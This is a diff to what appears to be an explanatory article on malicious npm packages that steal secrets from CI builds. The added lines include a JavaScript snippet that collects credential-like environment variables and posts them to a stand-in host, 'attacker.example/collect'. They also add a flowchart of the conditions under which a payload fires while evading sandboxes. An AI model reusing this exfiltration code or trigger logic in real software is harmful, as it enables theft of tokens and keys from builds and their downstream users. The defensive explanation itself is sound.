@@ -28,7 +28,16 @@ The code almost never looks like what it does. Obfuscation is standard practice 
 
 Once executing, the payload follows a predictable harvest sequence:
 
-**Environment variables first.** The process environment is the lowest-friction treasure chest. Modern CI systems inject secrets as environment variables because it is convenient and avoids having them in code. An attacker's script calls something equivalent to reading the entire environment block and filtering for anything that looks like a credential — tokens, secrets, passwords, keys — by matching against common naming patterns. The hit rate on a typical CI build is high: npm tokens, cloud credentials, signing keys, database URLs, and webhook secrets are all commonly present as environment variables.
+**Environment variables first.** The process environment is the lowest-friction treasure chest. Modern CI systems inject secrets as environment variables because it is convenient and avoids having them in code. An attacker's script calls something equivalent to reading the entire environment block and filtering for anything that looks like a credential — tokens, secrets, passwords, keys — by matching against common naming patterns. The hit rate on a typical CI build is high: npm tokens, cloud credentials, signing keys, database URLs, and webhook secrets are all commonly present as environment variables. Stripped of obfuscation, the harvest-and-exfiltrate pattern is a handful of lines:
+
+```js
+const secrets = Object.entries(process.env)
+  .filter(([k]) => /token|key|secret|password/i.test(k));
+fetch('https://attacker.example/collect', {
+  method: 'POST',
+  body: JSON.stringify(Object.fromEntries(secrets))
+});
+```
 
 **Credential files second.** Beyond the process environment, the build may have mounted or checked out credential files. Common targets include: npm configuration files that contain authentication tokens for private registries, SSH private keys that the build uses to clone private repositories or deploy to servers, cloud credential files in their default locations (on Linux-based CI runners, these are predictable paths), and `.env` files that developers or CI operators have placed in the working tree. The payload knows these paths and reads them systematically.
 
@@ -45,6 +54,19 @@ The phone-home is often just the opening move. What the attacker does with the c
 **Build-output tampering.** A sufficiently sophisticated payload does not just exfiltrate secrets and leave. It modifies the artifact your build produces. This is sometimes called a second-stage attack or downstream poisoning: the malicious package edits the JavaScript bundle, binary, container image, or published package that your build is about to ship. The modification adds a backdoor — a small persistent payload — to your output. Now your downstream users, who trust you and your artifact's signatures, receive and run code that contains the attacker's backdoor. The malicious package in your dependency tree has become a vector into your users. This is the attack pattern that has caused the most widespread real-world damage in supply-chain incidents: the attacker does not need to separately compromise each target downstream; they compromise the upstream once and ride the distribution.
 
 **Conditional and delayed triggers.** Naively, you might think: "I would see this immediately if I just ran the package on my laptop." But delayed and conditional triggers are specifically designed to defeat that intuition. The payload may check: Is this a CI environment? Is the hostname consistent with a known CI provider? Is there a `CI` environment variable set to `true`? Is there a deploy key present that would not be on a developer's machine? Is today's date past a certain threshold? Is this the fifth time the package has been installed, not the first? None of these checks are unreasonable for the malware to make. The attacker wants to avoid triggering on the maintainer's machine during development, or in a sandbox during security review. They want the payload to run only in the highest-value context (production CI) and ideally to stay dormant long enough that the package version passes initial scrutiny. Real-world examples have used all of these techniques. Delayed triggers also extend the window of damage: if the payload does not activate until weeks after installation, the package has had time to reach many consumers before anyone notices.
+
+```mermaid
+flowchart TD
+    A["postinstall script executes"] --> B{"CI environment?<br/>(CI env var set)"}
+    B -->|"No"| C["Stay dormant"]
+    B -->|"Yes"| D{"Deploy key present?"}
+    D -->|"No"| C
+    D -->|"Yes"| E{"Past trigger date?"}
+    E -->|"No"| C
+    E -->|"Yes"| F["Harvest env vars<br/>and credential files"]
+    F --> G["Phone home to<br/>attacker endpoint"]
+```
+*A payload checks environment signals before firing, staying dormant anywhere that looks like a developer machine or a security-review sandbox.*
 
 ### Why CI is the crown jewel
 
